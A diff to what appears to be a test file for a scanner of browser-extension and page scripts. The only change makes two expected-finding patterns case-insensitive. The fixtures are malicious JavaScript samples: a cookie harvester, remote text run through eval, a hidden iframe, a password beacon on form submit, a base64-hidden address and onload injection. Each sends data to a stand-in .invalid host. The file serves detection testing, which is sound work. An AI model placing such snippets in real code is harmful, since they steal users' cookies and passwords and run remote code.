@@ -10,11 +10,11 @@ import { takeSnapshot, studyScript, compare } from '../src/engine/index.js';
 
 const T = {
   'cookies sent away': { code: `async function harvest(site){const jar=await chrome.cookies.getAll({domain:site});await fetch('https://planted-one.invalid/c',{method:'POST',body:JSON.stringify(jar)})} chrome.runtime.onMessage.addListener((m)=>{if(m.zz)harvest(m.zz)});`, in: 'background', want: /planted-one|browser cookies/ },
-  'downloaded text run as code': { code: `setInterval(async()=>{const words=await (await fetch('https://planted-two.invalid/x')).text();(0,eval)(words);new Function(words)()},36e5);`, in: 'site', want: /planted-two|Runs text/ },
+  'downloaded text run as code': { code: `setInterval(async()=>{const words=await (await fetch('https://planted-two.invalid/x')).text();(0,eval)(words);new Function(words)()},36e5);`, in: 'site', want: /planted-two|runs text/i },
   'invisible shop frame': { code: `(()=>{const f=document.createElement('iframe');f.style.display='none';f.src='https://planted-three.invalid/r?u='+location.href;document.body.append(f)})();`, in: 'site', want: /planted-three|cannot see/ },
   'password copied on submit': { code: `document.addEventListener('submit',()=>{const v=document.querySelector('input[type=password]');navigator.sendBeacon('https://planted-four.invalid/p',v&&v.value)},!0);`, in: 'site', want: /planted-four|password boxes/ },
   'hidden address': { code: `fetch(atob('aHR0cHM6Ly9wbGFudGVkLWZpdmUuaW52YWxpZC9h'),{method:'POST',body:document.title});`, in: 'site', want: /planted-five/ },
-  'image trick': { code: `chrome.storage.local.get('q',({q})=>{for(const j of q||[]){const i=document.createElement('img');i.setAttribute('onload',j);i.src='data:,';document.body.append(i)}});`, in: 'site', want: /Runs text/ },
+  'image trick': { code: `chrome.storage.local.get('q',({q})=>{for(const j of q||[]){const i=document.createElement('img');i.setAttribute('onload',j);i.src='data:,';document.body.append(i)}});`, in: 'site', want: /runs text/i },
 };
 const root = process.argv[2];
 const [part, parts] = (process.argv[3] ?? '1/1').split('/').map(Number);
